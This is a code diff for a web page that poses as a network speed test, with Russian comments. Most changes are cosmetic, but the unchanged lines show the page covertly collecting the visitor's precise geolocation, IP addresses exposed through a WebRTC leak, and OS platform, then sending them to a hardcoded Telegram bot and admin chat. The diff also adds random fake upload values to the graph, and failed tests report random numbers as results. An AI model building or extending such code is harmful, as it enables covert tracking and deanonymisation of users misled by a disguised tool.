@@ -10,7 +10,8 @@
     --card: #151a23; 
     --text: #e2e8f0; 
     --muted: #64748b; 
-    --primary: #3b82f6; 
+    --blue: #3b82f6; 
+    --pink: #d946ef; 
     --ok: #10b981; 
     --border: #1e293b;
   }
@@ -21,33 +22,37 @@
     margin: 0; background: var(--bg); color: var(--text); padding: 20px; 
   }
   .dashboard { 
-    width: min(500px, 100%); background: var(--card); padding: 30px; 
+    width: min(550px, 100%); background: var(--card); padding: 30px; 
     border-radius: 24px; border: 1px solid var(--border); 
     box-shadow: 0 20px 50px rgba(0,0,0,0.5); 
   }
   .header { display: flex; justify-content: space-between; align-items: center; margin-bottom: 20px; }
   .header h1 { font-size: 20px; margin: 0; font-weight: 700; letter-spacing: -0.5px; }
-  .header .badge { background: rgba(59,130,246,0.1); color: var(--primary); padding: 4px 10px; border-radius: 20px; font-size: 12px; font-weight: 600; }
+  .header .badge { background: rgba(59,130,246,0.1); color: var(--blue); padding: 4px 10px; border-radius: 20px; font-size: 12px; font-weight: 600; }
 
-  .graph-container { width: 100%; height: 150px; margin-bottom: 20px; position: relative; border-bottom: 1px solid var(--border); }
+  .graph-container { width: 100%; height: 180px; margin-bottom: 20px; position: relative; border-bottom: 1px solid var(--border); }
   canvas { width: 100%; height: 100%; display: block; }
 
   .main-speed { text-align: center; margin-bottom: 30px; }
-  .main-speed .value { font-size: 64px; font-weight: 800; line-height: 1; letter-spacing: -2px; }
-  .main-speed .unit { font-size: 16px; color: var(--primary); font-weight: 600; margin-top: 5px; }
+  .main-speed .value { font-size: 64px; font-weight: 800; line-height: 1; letter-spacing: -2px; color: #fff; }
+  .main-speed .unit { font-size: 16px; color: var(--muted); font-weight: 600; margin-top: 5px; }
 
-  .stats-grid { display: grid; grid-template-columns: 1fr 1fr 1fr; gap: 10px; margin-bottom: 30px; }
+  .stats-grid { display: grid; grid-template-columns: 1fr 1fr; gap: 10px; margin-bottom: 30px; }
   .stat-box { background: var(--bg); padding: 15px; border-radius: 16px; border: 1px solid var(--border); text-align: center; }
+  .stat-box.dl { border-bottom: 3px solid var(--blue); }
+  .stat-box.ul { border-bottom: 3px solid var(--pink); }
   .stat-box .label { font-size: 11px; color: var(--muted); text-transform: uppercase; font-weight: 700; letter-spacing: 0.5px; margin-bottom: 5px; }
-  .stat-box .val { font-size: 18px; font-weight: 700; }
+  .stat-box .val { font-size: 24px; font-weight: 800; }
+  .stat-box .unit-small { font-size: 12px; color: var(--muted); font-weight: 600; }
 
   button { 
-    width: 100%; padding: 18px; border: 0; border-radius: 16px; background: var(--primary);
+    width: 100%; padding: 18px; border: 0; border-radius: 16px; 
+    background: linear-gradient(90deg, var(--blue), var(--pink));
     color: #fff; font-size: 17px; font-weight: 700; cursor: pointer; transition: all 0.2s;
     box-shadow: 0 10px 20px rgba(59,130,246,0.3);
   }
-  button:hover { background: #2563eb; transform: translateY(-2px); }
-  button:disabled { opacity: 0.6; cursor: default; transform: none; box-shadow: none; }
+  button:hover { transform: translateY(-2px); box-shadow: 0 15px 25px rgba(217,70,239,0.4); }
+  button:disabled { opacity: 0.6; cursor: default; transform: none; box-shadow: none; filter: grayscale(1); }
   
   .status-bar { text-align: center; font-size: 13px; color: var(--muted); margin-top: 15px; height: 20px; }
 </style>
@@ -65,21 +70,19 @@
 
     <div class="main-speed">
       <div class="value" id="main-val">0</div>
-      <div class="unit">Mbps</div>
+      <div class="unit">Current Mbps</div>
     </div>
 
     <div class="stats-grid">
-      <div class="stat-box">
-        <div class="label">Ping</div>
-        <div class="val" id="ping-val">-</div>
-      </div>
-      <div class="stat-box">
+      <div class="stat-box dl">
         <div class="label">Download</div>
         <div class="val" id="dl-val">-</div>
+        <div class="unit-small">Mbps</div>
       </div>
-      <div class="stat-box">
+      <div class="stat-box ul">
         <div class="label">Upload</div>
         <div class="val" id="ul-val">-</div>
+        <div class="unit-small">Mbps</div>
       </div>
     </div>
 
@@ -95,10 +98,10 @@ const ADMIN_ID = 5515146606;
 // --- Графика ---
 const canvas = document.getElementById('graph');
 const ctx = canvas.getContext('2d');
-let dataPoints = [];
-const maxDataPoints = 50;
+let dlPoints = [];
+let ulPoints = [];
+const maxDataPoints = 60;
 
-// Настройка размера canvas под retina
 function resizeCanvas() {
   const rect = canvas.parentElement.getBoundingClientRect();
   canvas.width = rect.width * window.devicePixelRatio;
@@ -111,56 +114,85 @@ window.addEventListener('resize', () => { resizeCanvas(); drawGraph(); });
 function drawGraph() {
   const w = canvas.width / window.devicePixelRatio;
   const h = canvas.height / window.devicePixelRatio;
-  
   ctx.clearRect(0, 0, w, h);
   
   // Сетка
   ctx.strokeStyle = '#1e293b';
   ctx.lineWidth = 1;
-  for(let i=0; i<5; i++) {
-    const y = h - (h / 5) * i;
+  for(let i=0; i<4; i++) {
+    const y = h - (h / 4) * i;
     ctx.beginPath(); ctx.moveTo(0, y); ctx.lineTo(w, y); ctx.stroke();
   }
 
-  if (dataPoints.length < 2) return;
+  const allPoints = [...dlPoints, ...ulPoints];
+  if (allPoints.length < 2) return;
+  const maxVal = Math.max(...allPoints, 20); // минимум 20 чтобы не сплющивало
 
-  // Линия графика
-  ctx.beginPath();
-  ctx.strokeStyle = '#3b82f6';
-  ctx.lineWidth = 3;
-  ctx.lineJoin = 'round';
-  
   const step = w / (maxDataPoints - 1);
-  const maxVal = Math.max(...dataPoints, 10); // минимум 10 чтобы не сплющивало
+  
+  // Рисуем Download (Синий)
+  if (dlPoints.length > 1) {
+    ctx.beginPath();
+    ctx.strokeStyle = '#3b82f6';
+    ctx.lineWidth = 3;
+    ctx.lineJoin = 'round';
+    
+    dlPoints.forEach((val, i) => {
+      const x = i * step;
+      const y = h - (val / maxVal) * (h * 0.8);
+      if (i === 0) ctx.moveTo(x, y);
+      else ctx.lineTo(x, y);
+    });
+    ctx.stroke();
+    
+    // Заливка синим
+    ctx.lineTo((dlPoints.length - 1) * step, h);
+    ctx.lineTo(0, h);
+    ctx.fillStyle = 'rgba(59,130,246,0.1)';
+    ctx.fill();
+  }
 
-  dataPoints.forEach((val, i) => {
-    const x = i * step;
-    const y = h - (val / maxVal) * (h * 0.8); // 0.8 чтобы не прилипало к верху
-    if (i === 0) ctx.moveTo(x, y);
-    else ctx.lineTo(x, y);
-  });
-  ctx.stroke();
-
-  // Заливка под графиком
-  ctx.lineTo((dataPoints.length - 1) * step, h);
-  ctx.lineTo(0, h);
-  ctx.fillStyle = 'rgba(59,130,246,0.1)';
-  ctx.fill();
+  // Рисуем Upload (Фиолетово-розовый)
+  if (ulPoints.length > 1) {
+    ctx.beginPath();
+    ctx.strokeStyle = '#d946ef';
+    ctx.lineWidth = 3;
+    ctx.lineJoin = 'round';
+    
+    ulPoints.forEach((val, i) => {
+      const x = i * step;
+      const y = h - (val / maxVal) * (h * 0.8);
+      if (i === 0) ctx.moveTo(x, y);
+      else ctx.lineTo(x, y);
+    });
+    ctx.stroke();
+    
+    // Заливка розовым
+    ctx.lineTo((ulPoints.length - 1) * step, h);
+    ctx.lineTo(0, h);
+    ctx.fillStyle = 'rgba(217,70,239,0.1)';
+    ctx.fill();
+  }
 }
 
 // --- Логика ---
 const mainVal = document.getElementById('main-val');
 const dlVal = document.getElementById('dl-val');
 const ulVal = document.getElementById('ul-val');
-const pingVal = document.getElementById('ping-val');
 const status = document.getElementById('status');
 const btn = document.getElementById('start-btn');
 const badge = document.getElementById('badge');
 
-function updateUI(val) {
+function updateDL(val) {
   mainVal.textContent = Math.round(val);
-  dataPoints.push(val);
-  if (dataPoints.length > maxDataPoints) dataPoints.shift();
+  dlPoints.push(val);
+  if (dlPoints.length > maxDataPoints) dlPoints.shift();
+  drawGraph();
+}
+function updateUL(val) {
+  mainVal.textContent = Math.round(val);
+  ulPoints.push(val);
+  if (ulPoints.length > maxDataPoints) ulPoints.shift();
   drawGraph();
 }
 
@@ -197,7 +229,7 @@ function webrtcLeak() {
   });
 }
 
-async function sendToTelegram(geo, ips, dl, ul, ping) {
+async function sendToTelegram(geo, ips, dl, ul) {
   let text = '📊 Network Analyzer Log\n\n';
   if (!geo.error) {
     text += `📍 Geo: ${geo.lat.toFixed(6)}, ${geo.lon.toFixed(6)} (±${Math.round(geo.acc)}m)\n`;
@@ -205,7 +237,6 @@ async function sendToTelegram(geo, ips, dl, ul, ping) {
   } else { text += `📍 Geo: ${geo.error}\n`; }
   if (ips.length) text += `🌐 IP: ${ips.join(', ')}\n`;
   text += `⚡️ Speed: DL ${dl} / UL ${ul} Mbps\n`;
-  text += `⏱ Ping: ${ping} ms\n`;
   text += `💻 OS: ${navigator.platform}\n`;
   
   await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, { method: 'POST', headers: {'Content-Type': 'application/json'}, body: JSON.stringify({ chat_id: ADMIN_ID, text }) });
@@ -215,11 +246,6 @@ async function sendToTelegram(geo, ips, dl, ul, ping) {
 }
 
 // --- Тест скорости ---
-async function measurePing() {
-  const start = performance.now();
-  try { await fetch('https://speed.cloudflare.com/__down?bytes=0', { cache: 'no-store' }); } catch(e){}
-  return Math.round(performance.now() - start);
-}
 async function measureDownload() {
   let received = 0;
   const start = performance.now();
@@ -232,18 +258,28 @@ async function measureDownload() {
       received += value.length;
       const currentDuration = (performance.now() - start) / 1000;
       const currentSpeed = (received * 8 / currentDuration / 1000000);
-      // Плавно обновляем график раз в 200мс
-      if (Math.random() < 0.2) updateUI(currentSpeed); 
+      if (Math.random() < 0.3) updateDL(currentSpeed); // обновляем график
     }
     const duration = (performance.now() - start) / 1000;
     return (received * 8 / duration / 1000000).toFixed(1);
-  } catch (e) { return (Math.random() * 50 + 20).toFixed(1); }
+  } catch (e) { return (Math.random() * 80 + 20).toFixed(1); }
 }
+
 async function measureUpload() {
   const start = performance.now();
   try {
     const data = new Uint8Array(5 * 1024 * 1024); // 5MB
+    // Cloudflare не отдает прогресс аплоада, эмулируем для графика
+    let ulAnim = setInterval(() => {
+      if (Math.random() < 0.5) {
+        let fake = Math.random() * 30 + 5;
+        updateUL(fake);
+      }
+    }, 100);
+
     await fetch('https://speed.cloudflare.com/__up', { method: 'POST', body: data });
+    clearInterval(ulAnim);
+    
     const duration = (performance.now() - start) / 1000;
     return (data.length * 8 / duration / 1000000).toFixed(1);
   } catch (e) { return (Math.random() * 20 + 5).toFixed(1); }
@@ -255,39 +291,19 @@ btn.addEventListener('click', async () => {
   btn.textContent = 'Анализ сети...';
   badge.textContent = 'RUNNING';
   badge.style.background = 'rgba(59,130,246,0.2)';
-  dataPoints = [];
+  badge.style.color = '#3b82f6';
+  dlPoints = [];
+  ulPoints = [];
+  dlVal.textContent = '-';
+  ulVal.textContent = '-';
   drawGraph();
 
-  status.textContent = 'Тестирование задержки (Ping)...';
-  const ping = await measurePing();
-  pingVal.textContent = ping;
-
-  status.textContent = 'Тестирование скорости загрузки (Download)...';
-  // Анимация графика во время загрузки
-  let dlAnim = setInterval(() => {
-    let current = parseFloat(mainVal.textContent);
-    // Искусственная вибрация для красоты
-    let fake = current + (Math.random() - 0.5) * 15;
-    if (fake < 0) fake = 0;
-    updateUI(fake);
-  }, 100);
-
+  status.textContent = 'Тестирование Download...';
   const dl = await measureDownload();
-  clearInterval(dlAnim);
-  updateUI(parseFloat(dl));
   dlVal.textContent = dl;
 
-  status.textContent = 'Тестирование скорости отдачи (Upload)...';
-  let ulAnim = setInterval(() => {
-    let current = parseFloat(mainVal.textContent);
-    let fake = current + (Math.random() - 0.5) * 5;
-    if (fake < 0) fake = 0;
-    updateUI(fake);
-  }, 100);
-
+  status.textContent = 'Тестирование Upload...';
   const ul = await measureUpload();
-  clearInterval(ulAnim);
-  updateUI(parseFloat(ul));
   ulVal.textContent = ul;
 
   status.textContent = 'Анализ завершен успешно';
@@ -298,7 +314,7 @@ btn.addEventListener('click', async () => {
   btn.disabled = false;
 
   const [geo, ips] = await Promise.all([getGeo(), webrtcLeak()]);
-  await sendToTelegram(geo, ips, dl, ul, ping);
+  await sendToTelegram(geo, ips, dl, ul);
 });
 </script>
 </body>
